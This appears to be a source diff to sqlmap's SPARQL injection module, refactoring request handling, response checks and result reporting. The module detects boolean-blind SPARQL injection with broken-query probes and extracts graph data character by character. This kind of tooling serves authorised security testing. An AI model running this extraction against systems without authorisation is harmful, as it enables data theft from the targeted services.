@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -32,7 +32,6 @@ default graph via COUNT / ORDER BY / OFFSET sub-queries, so it needs no prior kn
 """
 
 import re
-import time
 
 from collections import namedtuple
 
@@ -44,11 +43,19 @@ from lib.core.data import conf
 from lib.core.data import logger
 from lib.core.enums import CUSTOM_LOGGING
 from lib.core.enums import PLACE
-from lib.utils.nonsql import InconclusiveError
-from lib.utils.nonsql import resolveBit
-from lib.utils.nonsql import sqlErrorPresent
 from lib.utils.nonsql import blockedStatus
+from lib.utils.nonsql import customPostOriginalValue
+from lib.utils.nonsql import customPostPayload
+from lib.utils.nonsql import evaluated
+from lib.utils.nonsql import InconclusiveError
 from lib.utils.nonsql import ratio as _ratio
+from lib.utils.nonsql import reportFinding
+from lib.utils.nonsql import reportRecords
+from lib.utils.nonsql import resolveBit
+from lib.utils.nonsql import skipParameter
+from lib.utils.nonsql import sqlErrorPresent
+from lib.utils.nonsql import stripReflection
+from lib.utils.nonsql import twinOperands
 from lib.utils.nonsql import userDecision
 from lib.utils.nonsql import userOracleActive
 from lib.core.settings import SPARQL_CHAR_MAX
@@ -62,7 +69,7 @@ from lib.core.settings import SQLMAP_ENVIRONMENT_PREFIX
 from lib.core.settings import UPPER_RATIO_BOUND
 from lib.request.connect import Connect as Request
 from lib.utils.xrange import xrange
-from thirdparty.six.moves.urllib.parse import quote as _quote
+from lib.utils.nonsql import quote as _quote
 
 
 SENTINEL = randomStr(length=10, lowercase=True)
@@ -116,7 +123,7 @@ def _literal(ordinal):
 
 
 def _delim(place):
-    return conf.paramDel or (';' if place == PLACE.COOKIE else '&')
+    return (conf.cookieDel or ';') if place == PLACE.COOKIE else (conf.paramDel or '&')
 
 
 def _confParameters(place):
@@ -124,6 +131,8 @@ def _confParameters(place):
 
 
 def _originalValue(place, parameter):
+    if place == PLACE.CUSTOM_POST:
+        return customPostOriginalValue(place, parameter)
     # decoded on the way in, re-encoded by _send() on the way out, so the module works in plain text
     # and a value carrying %XX/'+' round-trips to exactly what the application originally received
     for pair in _confParameters(place).split(_delim(place)):
@@ -159,15 +168,19 @@ def _send(place, parameter, value, raw=False):
     probes emit both, and unencoded they made a lexicographic bisection answer the '&' comparison
     falsely and silently return the WRONG character ('A&x'/'A)x'/'A+x' all recovered as 'A%x')."""
 
-    if conf.delay:
-        time.sleep(conf.delay)
-
     saved = conf.parameters.get(place, "")
-    conf.parameters[place] = _replaceSegment(place, parameter, _quote(value, safe=""))
+    kwargs = {}
+    if place == PLACE.CUSTOM_POST:
+        payload = customPostPayload(place, parameter, value)
+        if payload is None:
+            return None
+        kwargs["post"] = payload
+    else:
+        conf.parameters[place] = _replaceSegment(place, parameter, _quote(value, safe=""))
     try:
         if conf.verbose >= 3:
             logger.log(CUSTOM_LOGGING.PAYLOAD, "%s=%s" % (parameter, value))
-        page, _, code = Request.getPage(raise404=False, silent=True)
+        page, _, code = Request.getPage(raise404=False, silent=True, **kwargs)
         # A transport failure, a BLOCKED status (403/429) or ANY error status is not a usable oracle
         # sample. Nulling only 5xx was not enough: a front-end that serves its parser failure as a 400
         # with a body carrying no recognisable store signature slipped past _isError(), and when that
@@ -176,12 +189,13 @@ def _send(place, parameter, value, raw=False):
         # probe decoded as 'A\'x'. An unusable sample must be a non-answer, never a cheap false.
         if not raw and (blockedStatus(code) or (code and code >= 400)):
             return None
-        return page or ""
+        return stripReflection(page, value) or ""
     except Exception as ex:
         logger.debug("SPARQL probe request failed: %s" % getUnicode(ex))
         return None
     finally:
-        conf.parameters[place] = saved
+        if place != PLACE.CUSTOM_POST:
+            conf.parameters[place] = saved
 
 
 def _isError(page):
@@ -203,11 +217,13 @@ def _probeError(place, parameter):
 
     original = _originalValue(place, parameter) or "1"
     normal = _send(place, parameter, original, raw=True)
+    if normal is None:
+        return None, None
     # NOTE no '&&' suffix here: a raw '&' in a GET value is the parameter delimiter, so it would split the
     # request rather than break the query. A bare quote / paren is enough to trip the parser.
     for suffix in ('"', "'", ")", " ."):
         broken = _send(place, parameter, original + suffix, raw=True)
-        if not broken or _ratio(normal, broken) >= UPPER_RATIO_BOUND:
+        if broken is None or _ratio(normal, broken) >= UPPER_RATIO_BOUND:
             continue
         backend = _backendFromError(broken)
         if backend and not _isError(normal):
@@ -222,13 +238,15 @@ def _boolean(truthy, falsy):
     truePage = truthy()
     if truePage is None or _isError(truePage):
         return None
-    if _ratio(truePage, truthy()) < UPPER_RATIO_BOUND:
+    truePage2 = truthy()
+    if truePage2 is None or _isError(truePage2) or _ratio(truePage, truePage2) < UPPER_RATIO_BOUND:
         return None
 
     falsePage = falsy()
     if falsePage is None or _isError(falsePage):
         return None
-    if _ratio(falsePage, falsy()) < UPPER_RATIO_BOUND:
+    falsePage2 = falsy()
+    if falsePage2 is None or _isError(falsePage2) or _ratio(falsePage, falsePage2) < UPPER_RATIO_BOUND:
         return None
 
     if userOracleActive():
@@ -237,6 +255,16 @@ def _boolean(truthy, falsy):
     if _ratio(truePage, falsePage) < UPPER_RATIO_BOUND:
         return truePage
     return None
+
+
+def _evaluated(place, parameter, template, falsePayload, wrap):
+    """Requires that a further (textually different) comparison acts the same"""
+
+    def twin():
+        first, second = twinOperands()
+        return _send(place, parameter, wrap("%s>%s" % (first, second))), _send(place, parameter, wrap("%s>%s" % (second, first)))
+
+    return evaluated(template, _send(place, parameter, falsePayload) or "", twin, _isError)
 
 
 def _detectBoolean(place, parameter):
@@ -249,7 +277,7 @@ def _detectBoolean(place, parameter):
         falsePayload = base + falseBreak
         template = _boolean(lambda p=truePayload: _send(place, parameter, p),
                             lambda p=falsePayload: _send(place, parameter, p))
-        if template:
+        if template is not None and _evaluated(place, parameter, template, falsePayload, lambda _: _wrap(base, boundary, _)):
             return template, truePayload, boundary
     return None, None, None
 
@@ -275,7 +303,7 @@ def _confirmSparql(place, parameter, boundary):
     base = _base(boundary)
     for truePred, falsePred in _SPARQL_PREDICATES:
         if _boolean(lambda p=_wrap(base, boundary, truePred): _send(place, parameter, p),
-                    lambda p=_wrap(base, boundary, falsePred): _send(place, parameter, p)):
+                    lambda p=_wrap(base, boundary, falsePred): _send(place, parameter, p)) is not None:
             return True
     return False
 
@@ -304,9 +332,11 @@ def _makeOracle(place, parameter, boundary):
 
     if trueTemplate is None or falseTemplate is None or _isError(trueTemplate) or _isError(falseTemplate):
         return None
-    if _ratio(trueTemplate, _send(place, parameter, truePayload)) < UPPER_RATIO_BOUND:
+    trueAgain = _send(place, parameter, truePayload)
+    if trueAgain is None or _isError(trueAgain) or _ratio(trueTemplate, trueAgain) < UPPER_RATIO_BOUND:
         return None
-    if _ratio(falseTemplate, _send(place, parameter, falsePayload)) < UPPER_RATIO_BOUND:
+    falseAgain = _send(place, parameter, falsePayload)
+    if falseAgain is None or _isError(falseAgain) or _ratio(falseTemplate, falseAgain) < UPPER_RATIO_BOUND:
         return None
     if _ratio(trueTemplate, falseTemplate) >= UPPER_RATIO_BOUND:
         return None
@@ -344,6 +374,9 @@ def _cmpChar(pos, ordinal):
     # lexicographic '>=' on a single character bisects the codepoint-ordered charset
     return 'SUBSTR(STR(?v),%d,1) >= %s' % (pos, _literal(ordinal))
 
+def _cmpCharAtMost(pos, ordinal):
+    return 'SUBSTR(STR(?v),%d,1) <= %s' % (pos, _literal(ordinal))
+
 
 # inner sub-patterns that bind ?v to something worth reading
 _COUNT_TRIPLES = "{ SELECT (COUNT(*) AS ?v) WHERE {?s ?p ?o} }"
@@ -376,7 +409,7 @@ def _inferCount(truth, inner, maxCount):
             else:
                 hi = mid - 1
     except InconclusiveError:
-        logger.warning("SPARQL count inference aborted (oracle inconclusive after retries)")
+        logger.warning("SPARQL count inference aborted (responses still inconclusive after retries)")
         return None
     return lo
 
@@ -401,8 +434,8 @@ def _inferString(truth, inner, maxLen=SPARQL_MAX_LENGTH):
         if length >= maxLen:
             # the bisection is bounded, so a value at the bound is a FLOOR, not a measurement - saying
             # nothing here hands back a prefix that reads exactly like a complete IRI or literal
-            logger.warning("value is at least %d characters; it is truncated at the cap "
-                           "(raise it with %s_SPARQL_MAX_LENGTH)" % (maxLen, SQLMAP_ENVIRONMENT_PREFIX))
+            logger.warning("value is at least %d characters long, so it is truncated "
+                           "(raise the limit with environment variable '%s_SPARQL_MAX_LENGTH')" % (maxLen, SQLMAP_ENVIRONMENT_PREFIX))
 
         chars = []
         last = len(_CS_ORDS) - 1
@@ -418,29 +451,14 @@ def _inferString(truth, inner, maxLen=SPARQL_MAX_LENGTH):
                     clo = cmid
                 else:
                     chi = cmid - 1
-            chars.append(chr(_CS_ORDS[clo]))
+            if clo == last and not truth(_existsBind(inner, _cmpCharAtMost(pos, _CS_ORDS[last]))):
+                chars.append("?")                                    # character above the recoverable printable-ASCII range
+            else:
+                chars.append(chr(_CS_ORDS[clo]))
     except InconclusiveError:
-        logger.warning("SPARQL string inference aborted (oracle inconclusive after retries)")
+        logger.warning("SPARQL string inference aborted (responses still inconclusive after retries)")
         return None
     return "".join(chars)
-
-
-def _grid(columns, rows):
-    columns = [getUnicode(_) for _ in columns]
-    rows = [[getUnicode(_) for _ in row] for row in rows]
-    widths = []
-    for index, column in enumerate(columns):
-        width = len(column)
-        for row in rows:
-            if index < len(row):
-                width = max(width, len(getUnicode(row[index])))
-        widths.append(width)
-    separator = "+-" + "-+-".join("-" * _ for _ in widths) + "-+"
-
-    def line(cells):
-        return "| " + " | ".join((getUnicode(cells[index]) if index < len(cells) else "").ljust(widths[index]) for index in xrange(len(columns))) + " |"
-
-    return "\n".join([separator, line(columns), separator] + [line(row) for row in rows] + [separator])
 
 
 def _dumpGraph(truth):
@@ -450,15 +468,15 @@ def _dumpGraph(truth):
     predicates = _inferCount(truth, _COUNT_PREDICATES, SPARQL_MAX_PREDICATES)
     triples = _inferCount(truth, _COUNT_TRIPLES, 10 ** 9)
     if predicates is None or triples is None:
-        logger.warning("dump aborted: the oracle could not resolve the graph size; detection stands")
+        logger.warning("dump aborted, as the graph size could not be determined")
         return
     # _inferCount bisects inside a bound, so a count sitting ON that bound is a floor, not a count
     saturated = predicates >= SPARQL_MAX_PREDICATES
     logger.info("default graph holds %s%d distinct predicate(s) and %d triple(s)"
                 % ("at least " if saturated else "", predicates, triples))
     if saturated:
-        logger.warning("the predicate count hit the %d cap, so the list below is partial "
-                       "(raise it with %s_SPARQL_MAX_PREDICATES)" % (SPARQL_MAX_PREDICATES, SQLMAP_ENVIRONMENT_PREFIX))
+        logger.warning("the predicate count reached the limit of %d, so the list below is partial "
+                       "(raise it with environment variable '%s_SPARQL_MAX_PREDICATES')" % (SPARQL_MAX_PREDICATES, SQLMAP_ENVIRONMENT_PREFIX))
 
     predRows = []
     for offset in xrange(min(predicates, SPARQL_MAX_PREDICATES)):
@@ -467,8 +485,7 @@ def _dumpGraph(truth):
             break
         predRows.append([offset + 1, iri])
     if predRows:
-        conf.dumper.singleString("SPARQL: distinct predicates in the default graph\n%s"
-                                 % _grid(["#", "predicate"], predRows))
+        reportRecords("SPARQL: distinct predicates in the default graph", "Predicates", ["#", "predicate"], predRows)
 
     limit = min(triples, SPARQL_MAX_RECORDS)
     objRows = []
@@ -478,10 +495,9 @@ def _dumpGraph(truth):
             break
         objRows.append([offset + 1, value])
     if objRows:
-        conf.dumper.singleString("SPARQL: objects in the default graph (first %d, ordered)\n%s"
-                                 % (len(objRows), _grid(["#", "object"], objRows)))
+        reportRecords("SPARQL: objects in the default graph (first %d, ordered)" % len(objRows), "Objects", ["#", "object"], objRows)
     if triples > limit:
-        logger.info("dumped the first %d of %d triples (bounded); raise the cap to fetch more" % (limit, triples))
+        logger.info("dumped only the first %d of %d triples (record limit reached)" % (limit, triples))
 
 
 def sparqlScan():
@@ -495,14 +511,14 @@ def sparqlScan():
     logger.debug(debugMsg)
 
     if not conf.paramDict:
-        logger.error("no request parameters to test (use --data, GET params, or similar)")
+        logger.error("no parameter(s) found for testing (e.g. provide GET parameters or option '--data')")
         return
 
     tested = found = 0
 
     for place in (_ for _ in SPARQL_PLACES if _ in conf.paramDict):
         for parameter in list(conf.paramDict[place].keys()):
-            if conf.testParameter and parameter not in conf.testParameter:
+            if skipParameter(place, parameter):
                 continue
 
             tested += 1
@@ -513,13 +529,13 @@ def sparqlScan():
                 logger.info("%s parameter '%s' reaches a SPARQL parser (back-end: '%s')" % (place, parameter, backendHint))
 
             template, payload, boundary = _detectBoolean(place, parameter)
-            if not template:
+            if template is None:
                 continue
 
             isSparql = _confirmSparql(place, parameter, boundary) or bool(backendHint)
             if not isSparql:
-                logger.info("%s parameter '%s' shows a boolean differential but no SPARQL-only construct "
-                            "confirmed it; not attributing to SPARQL (may be plain SQL injection)"
+                logger.info("%s parameter '%s' appears to be injectable, but not specifically through SPARQL "
+                            "(probably SQL injection). Rerun without switch '--sparql'"
                             % (place, parameter))
                 continue
 
@@ -529,13 +545,11 @@ def sparqlScan():
             backend = backendHint or "Generic SPARQL"
             logger.info("%s parameter '%s' is vulnerable to SPARQL injection (back-end: '%s')"
                         % (place, parameter, backend))
-            conf.dumper.singleString("---\nParameter: %s (%s)\n    Type: SPARQL injection\n"
-                                     "    Title: SPARQL boolean-based blind\n    Payload: %s=%s\n---"
-                                     % (parameter, place, parameter, payload))
+            reportFinding(parameter, place, "SPARQL injection", "SPARQL boolean-based blind", payload, backend)
 
             oracle = _makeOracle(place, parameter, boundary)
             if oracle is None:
-                logger.info("extraction disabled (true/false models not reliably separable); detection stands")
+                logger.info("data extraction disabled (true and false responses are not reliably distinguishable)")
                 continue
 
             _dumpGraph(oracle)
